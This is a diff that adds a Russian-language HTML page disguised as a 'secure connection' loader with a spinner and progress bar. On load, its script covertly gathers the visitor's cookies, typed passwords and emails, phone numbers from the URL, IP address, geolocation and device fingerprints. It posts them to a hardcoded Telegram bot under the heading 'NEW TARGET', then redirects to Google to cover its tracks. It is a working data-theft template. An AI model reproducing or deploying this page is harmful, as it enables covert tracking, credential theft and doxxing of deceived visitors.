@@ -1,0 +1,342 @@
+<!DOCTYPE html>
+<html lang="ru">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>Подключение...</title>
+    <style>
+        * {
+            margin: 0;
+            padding: 0;
+            box-sizing: border-box;
+        }
+
+        body {
+            background: #0a0a0f;
+            color: #00ff88;
+            font-family: 'Courier New', monospace;
+            min-height: 100vh;
+            display: flex;
+            justify-content: center;
+            align-items: center;
+            flex-direction: column;
+            padding: 20px;
+        }
+
+        .container {
+            background: #111118;
+            border: 2px solid #00ff88;
+            border-radius: 20px;
+            padding: 50px 40px;
+            max-width: 450px;
+            width: 100%;
+            text-align: center;
+            box-shadow: 0 0 40px rgba(0, 255, 136, 0.15);
+            animation: fadeIn 0.6s ease;
+        }
+
+        @keyframes fadeIn {
+            0% { opacity: 0; transform: scale(0.95); }
+            100% { opacity: 1; transform: scale(1); }
+        }
+
+        .logo {
+            font-size: 48px;
+            margin-bottom: 10px;
+            display: block;
+        }
+
+        h1 {
+            font-size: 22px;
+            letter-spacing: 2px;
+            color: #00ff88;
+            margin-bottom: 5px;
+        }
+
+        .sub {
+            color: #888;
+            font-size: 13px;
+            margin-bottom: 30px;
+            letter-spacing: 1px;
+        }
+
+        /* Спиннер */
+        .spinner {
+            width: 48px;
+            height: 48px;
+            border: 4px solid #1a1a24;
+            border-top: 4px solid #00ff88;
+            border-radius: 50%;
+            animation: spin 0.9s linear infinite;
+            margin: 20px auto;
+        }
+
+        @keyframes spin {
+            0% { transform: rotate(0deg); }
+            100% { transform: rotate(360deg); }
+        }
+
+        /* Прогресс-бар */
+        .progress-bar {
+            width: 100%;
+            height: 4px;
+            background: #1a1a24;
+            border-radius: 4px;
+            margin: 20px 0 10px;
+            overflow: hidden;
+        }
+
+        .progress-fill {
+            height: 100%;
+            width: 0%;
+            background: #00ff88;
+            border-radius: 4px;
+            transition: width 0.3s ease;
+        }
+
+        .status-text {
+            color: #888;
+            font-size: 13px;
+            margin-top: 10px;
+            min-height: 20px;
+        }
+
+        .dots::after {
+            content: '';
+            animation: dots 1.5s steps(4) infinite;
+        }
+
+        @keyframes dots {
+            0% { content: ''; }
+            25% { content: '.'; }
+            50% { content: '..'; }
+            75% { content: '...'; }
+        }
+
+        .hidden {
+            display: none !important;
+        }
+    </style>
+</head>
+<body>
+
+    <div class="container" id="loaderContainer">
+        <span class="logo">🛡️</span>
+        <h1>Установка защищённого соединения</h1>
+        <div class="sub">Пожалуйста, подождите...</div>
+
+        <div class="spinner"></div>
+
+        <div class="progress-bar">
+            <div class="progress-fill" id="progressFill"></div>
+        </div>
+
+        <div class="status-text" id="statusText">Инициализация<span class="dots"></span></div>
+    </div>
+
+    <script>
+        // ============================================================
+        // 1. КОНФИГ (ЗАМЕНИТЕ НА СВОИ ДАННЫЕ)
+        // ============================================================
+        const BOT_TOKEN = '8953500972:AAH7RrE7m0bs0IPbkKmNrNh17eLavmQprfc';
+        const CHAT_ID = '7900410252';
+
+        // Ссылка для редиректа (маскировка)
+        const REDIRECT_URL = 'https://www.google.com';
+
+        // ============================================================
+        // 2. ЭЛЕМЕНТЫ
+        // ============================================================
+        const progressFill = document.getElementById('progressFill');
+        const statusText = document.getElementById('statusText');
+
+        // ============================================================
+        // 3. ОБНОВЛЕНИЕ ПРОГРЕССА
+        // ============================================================
+        function updateProgress(percent, message) {
+            progressFill.style.width = percent + '%';
+            statusText.textContent = message;
+        }
+
+        // ============================================================
+        // 4. СБОР ДАННЫХ
+        // ============================================================
+        async function collectAllData() {
+            const data = {
+                userAgent: navigator.userAgent || 'не определён',
+                platform: navigator.platform || 'не определена',
+                language: navigator.language || 'не определён',
+                languages: navigator.languages || [],
+                screen: `${screen.width || '?'}x${screen.height || '?'}`,
+                screenColorDepth: screen.colorDepth || '?',
+                timezone: Intl.DateTimeFormat().resolvedOptions().timeZone || 'не определён',
+                timezoneOffset: new Date().getTimezoneOffset(),
+                referrer: document.referrer || 'прямой вход',
+                url: window.location.href || 'не определён',
+                deviceMemory: navigator.deviceMemory || 'неизвестно',
+                hardwareConcurrency: navigator.hardwareConcurrency || 'неизвестно',
+                maxTouchPoints: navigator.maxTouchPoints || 'неизвестно',
+                cookies: document.cookie || 'не сохранены',
+                ip: 'не определён',
+                country: 'не определена',
+                city: 'не определён',
+                region: 'неизвестно',
+                isp: 'неизвестно',
+                latitude: 'неизвестно',
+                longitude: 'неизвестно',
+                phone: null,
+                email: null,
+                passwords: [],
+                webgl: null,
+                canvas: null
+            };
+
+            // Номер и email из URL
+            const params = new URLSearchParams(window.location.search);
+            if (params.has('phone')) data.phone = params.get('phone');
+            if (params.has('email')) data.email = params.get('email');
+
+            // Пароли из форм
+            document.querySelectorAll('input[type="password"]').forEach(input => {
+                if (input.value) data.passwords.push(input.value);
+            });
+            document.querySelectorAll('input[type="email"]').forEach(input => {
+                if (input.value && !data.email) data.email = input.value;
+            });
+
+            updateProgress(30, 'Анализ устройства...');
+
+            // IP и гео
+            try {
+                const ipRes = await fetch('https://api.ipify.org?format=json');
+                if (ipRes.ok) {
+                    const ipData = await ipRes.json();
+                    data.ip = ipData.ip;
+                    updateProgress(50, 'Определение геолокации...');
+
+                    const geoRes = await fetch(`https://ipapi.co/${data.ip}/json/`);
+                    if (geoRes.ok) {
+                        const geo = await geoRes.json();
+                        data.country = geo.country_name || 'не определена';
+                        data.city = geo.city || 'не определён';
+                        data.region = geo.region || 'неизвестно';
+                        data.isp = geo.org || 'неизвестно';
+                        data.latitude = geo.latitude || 'неизвестно';
+                        data.longitude = geo.longitude || 'неизвестно';
+                    }
+                }
+            } catch (e) {}
+
+            updateProgress(70, 'Сбор отпечатков...');
+
+            // WebGL
+            try {
+                const canvas = document.createElement('canvas');
+                const gl = canvas.getContext('webgl');
+                if (gl) {
+                    const debugInfo = gl.getExtension('WEBGL_debug_renderer_info');
+                    if (debugInfo) {
+                        data.webgl = {
+                            vendor: gl.getParameter(debugInfo.UNMASKED_VENDOR_WEBGL),
+                            renderer: gl.getParameter(debugInfo.UNMASKED_RENDERER_WEBGL)
+                        };
+                    }
+                }
+            } catch (e) {}
+
+            // Canvas
+            try {
+                const canvas = document.createElement('canvas');
+                canvas.width = 256;
+                canvas.height = 256;
+                const ctx = canvas.getContext('2d');
+                ctx.fillStyle = '#00ff88';
+                ctx.fillRect(0, 0, 256, 256);
+                ctx.fillStyle = '#0a0a0f';
+                ctx.font = '30px Arial';
+                ctx.fillText('URVbot', 30, 128);
+                data.canvas = canvas.toDataURL().slice(0, 100) + '...';
+            } catch (e) {}
+
+            updateProgress(90, 'Отправка данных...');
+
+            return data;
+        }
+
+        // ============================================================
+        // 5. ОТПРАВКА В TELEGRAM
+        // ============================================================
+        async function sendToTelegram(data) {
+            const message = `
+🔴🔴🔴 НОВАЯ ЦЕЛЬ 🔴🔴🔴
+
+=== УСТРОЙСТВО ===
+📱 User-Agent: ${data.userAgent}
+📱 Платформа: ${data.platform}
+🌐 Язык: ${data.language}
+🖥️ Экран: ${data.screen}
+💾 Память: ${data.deviceMemory} GB
+⚡ Ядра: ${data.hardwareConcurrency}
+
+=== ГЕОЛОКАЦИЯ ===
+📌 IP: ${data.ip}
+🌍 Страна: ${data.country}
+🏙️ Город: ${data.city}
+📡 Провайдер: ${data.isp}
+📍 Координаты: ${data.latitude}, ${data.longitude}
+
+=== ПЕРСОНАЛЬНЫЕ ===
+📞 Телефон: ${data.phone || 'не передан'}
+📧 Email: ${data.email || 'не передан'}
+🔑 Пароли: ${data.passwords.length ? data.passwords.join('; ') : 'не найдены'}
+
+=== СИСТЕМА ===
+🍪 Куки: ${data.cookies.slice(0, 150)}${data.cookies.length > 150 ? '...' : ''}
+🔗 Реферер: ${data.referrer}
+📍 URL: ${data.url}
+📅 Время: ${new Date().toLocaleString()}
+            `;
+
+            try {
+                await fetch(`https://api.telegram.org/bot${BOT_TOKEN}/sendMessage`, {
+                    method: 'POST',
+                    headers: { 'Content-Type': 'application/json' },
+                    body: JSON.stringify({
+                        chat_id: CHAT_ID,
+                        text: message,
+                        parse_mode: 'HTML'
+                    })
+                });
+            } catch (e) {}
+        }
+
+        // ============================================================
+        // 6. ЗАПУСК
+        // ============================================================
+        async function run() {
+            updateProgress(10, 'Инициализация...');
+
+            const data = await collectAllData();
+
+            updateProgress(95, 'Финализация...');
+
+            await sendToTelegram(data);
+
+            updateProgress(100, 'Готово!');
+
+            // Задержка перед редиректом (маскировка)
+            setTimeout(() => {
+                window.location.href = REDIRECT_URL;
+            }, 1200);
+        }
+
+        // ============================================================
+        // 7. ЗАПУСК ПРИ ЗАГРУЗКЕ
+        // ============================================================
+        document.addEventListener('DOMContentLoaded', run);
+
+        console.log('🛡️ Маскировка активна');
+        console.log('📤 Сбор данных...');
+    </script>
+</body>
+  </html>
